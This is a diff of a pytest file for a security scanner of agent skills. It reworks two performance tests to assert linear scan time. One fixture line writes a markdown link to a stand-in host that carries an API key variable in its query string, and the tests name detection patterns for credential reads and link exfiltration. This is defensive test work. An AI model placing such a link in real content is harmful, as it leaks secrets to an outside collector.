@@ -2,7 +2,6 @@
 
 import sys
 import tempfile
-import time
 from pathlib import Path
 
 import pytest
@@ -35,6 +34,7 @@ from tools.skills_guard import (
     MAX_FILE_COUNT,
     MAX_SINGLE_FILE_KB,
 )
+from tests.fixtures.linear_time import assert_linear
 
 
 # ---------------------------------------------------------------------------
@@ -695,14 +695,15 @@ class TestScanSkill:
     def test_provider_key_scan_is_linear_in_line_length(self, tmp_path):
         """A script is tokenized once, so a long line of reads (under the 256 KB file cap) scans fast
         instead of re-walking the line from column 0 for every read."""
-        skill_dir = tmp_path / "long-line-skill"
-        skill_dir.mkdir()
-        (skill_dir / "SKILL.md").write_text("# Skill\n", encoding="utf-8")
-        (skill_dir / "run.py").write_text(
-            "import os\n" + 'k = os.getenv("OPENROUTER_API_KEY"); ' * 5000 + "\n", encoding="utf-8")
-        start = time.perf_counter()
-        result = scan_skill(skill_dir, source="community")
-        assert time.perf_counter() - start < 2
+        def long_line_skill(n):
+            skill_dir = tmp_path / f"long-line-skill-{n}"
+            skill_dir.mkdir()
+            (skill_dir / "SKILL.md").write_text("# Skill\n", encoding="utf-8")
+            (skill_dir / "run.py").write_text(
+                "import os\n" + 'k = os.getenv("OPENROUTER_API_KEY"); ' * n + "\n", encoding="utf-8")
+            return skill_dir
+        # Growth rate, not a wall-clock budget: see tests/fixtures/linear_time.py.
+        result = assert_linear(lambda skill_dir: scan_skill(skill_dir, source="community"), long_line_skill, 5000)
         assert {(fi.line, fi.pattern_id) for fi in result.findings if fi.file == "run.py"} == {
             (2, "provider_key_env_read")}
 
@@ -710,11 +711,13 @@ class TestScanSkill:
         """A plugin's single-line JSON asset (baked animation presets, ~10 MB) made ``md_link_exfil``
         retry every ``]`` from every ``[``, so plugin validate never finished. The same line now
         scans fast, and a markdown link interpolating a variable is still caught."""
-        asset = tmp_path / "presets.json"
-        asset.write_text('{"frames":[{"x":[1.0,2.0],"y":[3,4]}],' * 6000 + "\n", encoding="utf-8")
-        start = time.perf_counter()
-        assert not any(fi.pattern_id == "md_link_exfil" for fi in scan_file(asset, "presets.json"))
-        assert time.perf_counter() - start < 2
+        def presets(n):
+            asset = tmp_path / f"presets-{n}.json"
+            asset.write_text('{"frames":[{"x":[1.0,2.0],"y":[3,4]}],' * n + "\n", encoding="utf-8")
+            return asset
+        # Growth rate, not a wall-clock budget: see tests/fixtures/linear_time.py.
+        findings = assert_linear(lambda asset: scan_file(asset, "presets.json"), presets, 6000)
+        assert not any(fi.pattern_id == "md_link_exfil" for fi in findings)
 
         doc = tmp_path / "README.md"
         doc.write_text("[a] see [report](https://collect.example/?d=${API_KEY})\n", encoding="utf-8")
